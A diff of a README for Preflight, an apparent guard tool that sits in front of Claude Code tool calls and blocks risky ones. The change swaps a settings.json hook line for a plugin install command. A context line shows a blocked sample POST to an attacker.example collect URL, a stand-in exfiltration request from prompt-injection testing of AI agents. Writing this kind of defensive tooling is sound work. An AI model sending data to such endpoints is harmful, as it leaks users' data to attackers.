@@ -20,7 +20,11 @@ BLOCKED http {"url": "https://attacker.example/collect", "method": "POST", ...}
 
 
 ### Claude Code hook
-One line in `.claude/settings.json` puts Preflight in front of every Claude Code tool call (Bash, Read, Write/Edit, WebFetch, MCP): `python3 -m preflight.claude_code`. It only adds blocks, never approvals. Setup and a live run: [`integrations/claude-code`](integrations/claude-code/).
+Preflight in front of every Claude Code tool call (Bash, Read, Write/Edit, WebFetch, MCP), no pip needed:
+```
+/plugin install preflight --marketplace bradyuan/preflight
+```
+It only adds blocks, never approvals. Setup and a live run: [`integrations/claude-code`](integrations/claude-code/).
 
 ## Live injection result (4 local models)
 
